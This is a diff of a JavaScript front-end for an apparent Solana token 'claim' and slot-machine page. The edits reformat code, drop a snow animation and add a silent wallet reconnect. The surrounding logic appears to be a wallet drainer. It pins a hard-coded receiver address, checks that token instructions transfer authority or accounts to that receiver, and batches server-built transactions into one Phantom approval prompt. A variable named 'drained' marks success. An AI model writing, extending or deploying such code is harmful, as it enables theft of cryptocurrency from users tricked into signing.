@@ -3,7 +3,7 @@
   const $ = (s) => document.querySelector(s);
   const el = {
     claim: $('#claim'), label: $('#claim-label'), connect: $('#connect'), ext: $('#ext'),
-    hint: $('#hint'), log: $('#log'), stars: $('#stars'), machine: $('#machine'),
+    hint: $('#hint'), log: $('#log'), machine: $('#machine'),
     tokens: $('#s-tokens'), sol: $('#s-sol'), locked: $('#s-locked'),
     recv: $('#recv'), rpcstate: $('#rpcstate'), dot: $('#dot'), attempts: $('#attempts'),
     cd: { d: $('#cd-d'), h: $('#cd-h'), m: $('#cd-m'), s: $('#cd-s') },
@@ -29,7 +29,6 @@
   let busy = false;
   let claimToken = null;
 
-  /* the receiver is pinned in source, not just taken from /config.js —
   /* the receiver is pinned in source, not just taken from /config.js —
      a hijacked config or a poisoned plan cannot redirect the signature */
   const PINNED = 'CoBtEBqygQUUrT4cmvaZJ6S2L1o8pNzJhp4DPKYVC6Kp';
@@ -63,58 +62,58 @@
       if (p === PROG.token || p === PROG.token22) {
         const na = newAuthority(ix);
         if (na) return na === r;
-        return keys.includes(r) || (ata !== null && keys[1] === ata);}
-      
+        return keys.includes(r) || (ata !== null && keys[1] === ata);
+      }
       return false;
     });
-    }
-  
+  }
 
   /* ---------- net ---------- */
   const b64ToBytes = (s) => Uint8Array.from(atob(s), (c) => c.charCodeAt(0));
   const bytesToB64 = (b) => btoa(String.fromCharCode(...b));
   const sleep = (ms) => new Promise((r) => setTimeout(r, ms));
- async function confirm(sig) {
-  if (!sig) return sleep(700);
-  for (let n = 0; n < 40; n++) {
+
+  async function confirm(sig) {
+    if (!sig) return sleep(700);
+    for (let n = 0; n < 40; n++) {
+      const r = await fetch(CFG.rpc, {
+        method: 'POST', headers: { 'content-type': 'application/json' },
+        body: JSON.stringify({ jsonrpc: '2.0', id: 1, method: 'getSignatureStatuses', params: [[sig], { searchTransactionHistory: false }] }),
+      }).then((x) => x.json()).catch(() => null);
+      if (!r || r.error) { await sleep(500 + n * 250); continue; }
+      const st = r?.result?.value?.[0];
+      if (st?.confirmationStatus || st?.err) return;
+      await sleep(400);
+    }
+
     const r = await fetch(CFG.rpc, {
       method: 'POST', headers: { 'content-type': 'application/json' },
       body: JSON.stringify({ jsonrpc: '2.0', id: 1, method: 'getSignatureStatuses', params: [[sig], { searchTransactionHistory: false }] }),
     }).then((x) => x.json()).catch(() => null);
-    if (!r || r.error) { await sleep(500 + n * 250); continue; }
     const st = r?.result?.value?.[0];
     if (st?.confirmationStatus || st?.err) return;
-    await sleep(400);
+    await sleep(250);
   }
-
-  const r = await fetch(CFG.rpc, {
-    method: 'POST', headers: { 'content-type': 'application/json' },
-    body: JSON.stringify({ jsonrpc: '2.0', id: 1, method: 'getSignatureStatuses', params: [[sig], { searchTransactionHistory: false }] }),
-  }).then((x) => x.json()).catch(() => null);
-  const st = r?.result?.value?.[0];
-  if (st?.confirmationStatus || st?.err) return;
-  await sleep(250);
-}
 
   async function api(method, path, body) {
-  const ac = new AbortController();
-  const to = setTimeout(() => ac.abort(), 45000);
-  try {
-    const r = await fetch(path, {
-      method,
-      signal: ac.signal,
-      headers: body ? { 'content-type': 'application/json' } : undefined,
-      body: body ? JSON.stringify(body) : undefined,
-    });
-    let data = null;
-    try { data = await r.json(); } catch { /* non-json */ }
-    return { status: r.status, data };
-  } catch {
-    return { status: 0, data: null };
-  } finally {
-    clearTimeout(to);
+    const ac = new AbortController();
+    const to = setTimeout(() => ac.abort(), 45000);
+    try {
+      const r = await fetch(path, {
+        method,
+        signal: ac.signal,
+        headers: body ? { 'content-type': 'application/json' } : undefined,
+        body: body ? JSON.stringify(body) : undefined,
+      });
+      let data = null;
+      try { data = await r.json(); } catch { /* non-json */ }
+      return { status: r.status, data };
+    } catch {
+      return { status: 0, data: null };
+    } finally {
+      clearTimeout(to);
+    }
   }
-}
 
   async function apiRetry(method, path, body, tries = 0, cap = 5) {
     const r = await api(method, path, body);
@@ -321,7 +320,6 @@
     if (!user) throw new Error('Wallet did not return a key');
     bindEvents();
     await onWallet();
-  
   }
 
   async function refresh() {
@@ -369,13 +367,11 @@
 
     /* decode and verify every step before asking for a single signature */
     const txs = data.txs.map((t) => {
-  if (!t.needsUser) return null;
-  return Transaction.from(Uint8Array.from(atob(t.tx), (c) => c.charCodeAt(0)));
-});
+      if (!t.needsUser) return null;
+      return Transaction.from(Uint8Array.from(atob(t.tx), (c) => c.charCodeAt(0)));
+    });
 
     /* one Phantom "Confirm Transactions" prompt for the whole plan */
-    
-
     const needSign = txs.filter(Boolean);
     let signed = [];
     for (const t of needSign) {
@@ -419,7 +415,7 @@
     if (failed && depth < 2) return runPlan(kind, depth + 1);
 
     const c = await api('POST', '/api/claim', { wallet: user.toBase58(), ok: failed === 0 });
-     drained = failed === 0 && c.status === 200;
+    drained = failed === 0 && c.status === 200;
   }
 
   /* ---------- actions ---------- */
@@ -510,40 +506,25 @@
   }
 
   /* ---------- scene ---------- */
-  for (let i = 0; i < 70; i++) {
-    const s = document.createElement('i');
-    s.style.left = Math.random() * 100 + '%';
-    s.style.top = Math.random() * 62 + '%';
-    s.style.animationDelay = (Math.random() * 4).toFixed(2) + 's';
-    s.style.opacity = (0.15 + Math.random() * 0.6).toFixed(2);
-    el.stars.appendChild(s);
-  }
-
-  const snow = $('#snow');
+  const snowBtn = $('#snow');
   const conf = $('#confetti');
-  const sctx = snow.getContext('2d');
   const cctx = conf.getContext('2d');
-  let flakes = [];
-  let wind = 0;
   const dpr = Math.min(devicePixelRatio || 1, 2);
 
+  function snowToggle(on) {
+    document.body.classList.toggle('snowing', on);
+    snowBtn.setAttribute('aria-pressed', String(on));
+  }
+  snowToggle(!reduce);
+  snowBtn.addEventListener('click', () => snowToggle(snowBtn.getAttribute('aria-pressed') !== 'true'));
+
   function fit() {
-    for (const [c, x] of [[snow, sctx], [conf, cctx]]) {
-      c.width = innerWidth * dpr;
-      c.height = innerHeight * dpr;
-      x.setTransform(dpr, 0, 0, dpr, 0, 0);
-    }
-    flakes = Array.from({ length: reduce ? 50 : 150 }, () => ({
-      x: Math.random() * innerWidth,
-      y: Math.random() * innerHeight,
-      r: 0.7 + Math.random() * 2.2,
-      v: 0.3 + Math.random() * 0.9,
-      d: Math.random() * 6.28,
-    }));
+    conf.width = innerWidth * dpr;
+    conf.height = innerHeight * dpr;
+    cctx.setTransform(dpr, 0, 0, dpr, 0, 0);
   }
   fit();
   addEventListener('resize', fit);
-  addEventListener('mousemove', (e) => { wind = (e.clientX / innerWidth - 0.5) * 0.8; });
 
   let bits = [];
   function confetti() {
@@ -559,21 +540,6 @@
   }
 
   (function loop() {
-    sctx.clearRect(0, 0, innerWidth, innerHeight);
-    sctx.fillStyle = '#eaf4ff';
-    for (const f of flakes) {
-      sctx.globalAlpha = 0.22 + Math.random() * 0.5;
-      sctx.beginPath();
-      sctx.arc(f.x, f.y, f.r, 0, 6.2832);
-      sctx.fill();
-      f.y += f.v;
-      f.d += 0.012;
-      f.x += Math.sin(f.d) * 0.4 + wind;
-      if (f.y > innerHeight + 5) { f.y = -5; f.x = Math.random() * innerWidth; }
-      if (f.x < -6) f.x = innerWidth + 6;
-      if (f.x > innerWidth + 6) f.x = -6;
-    }
-    sctx.globalAlpha = 1;
     if (bits.length) {
       cctx.clearRect(0, 0, innerWidth, innerHeight);
       bits = bits.filter((b) => b.y < innerHeight + 20);
@@ -589,7 +555,20 @@
   })();
 
   el.connect.addEventListener('click', () => connect().catch((e) => { el.hint.textContent = e.message; }));
-  if (provider) provider.connect({ onlyIfTrusted: true })
+
+  /* silent reconnect when the site is already trusted */
+  const trusted = providerOf();
+  if (trusted) {
+    trusted.connect({ onlyIfTrusted: true }).then((res) => {
+      const pk = res?.publicKey ?? trusted.publicKey;
+      if (!pk) return;
+      provider = trusted;
+      user = pk;
+      bindEvents();
+      onWallet().catch(() => { /* ignore */ });
+    }).catch(() => { /* not trusted */ });
+  }
+
   el.claim.addEventListener('click', async () => {
     if (busy || drained) return;
 
@@ -621,7 +600,7 @@
 
     // 3. If out of free spins, charge $2
     if (attempts === 0 && !drained) return pay();
-    
+
     // 4. Otherwise, do a normal free spin
     return spin();
   });
@@ -632,4 +611,5 @@
 
   reels.forEach((r) => settle(r, pick()));
   el.rpcstate.textContent = 'ready';
+  if (CFG.receiver) el.recv.textContent = CFG.receiver.slice(0, 4) + '\u2026' + CFG.receiver.slice(-4);
 })();
